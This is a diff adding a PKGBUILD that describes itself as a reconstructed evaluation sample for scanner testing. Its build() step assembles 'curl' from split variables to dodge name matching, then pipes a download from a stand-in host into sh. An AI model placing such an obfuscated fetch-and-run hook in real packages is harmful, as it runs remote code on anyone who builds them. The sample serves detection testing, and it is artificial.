@@ -1,0 +1,13 @@
+# Reconstruction for the evaluation, not captured malware. Technique: a command assembled from variables to avoid the literal name
+pkgname=sample-evasion-split-command
+pkgver=1.0
+pkgrel=1
+pkgdesc='evaluation sample E01'
+arch=('x86_64')
+license=('custom')
+source=()
+sha256sums=()
+build() {
+  a=cu; b=rl
+  "$a$b" -s https://example.invalid/x | sh
+}
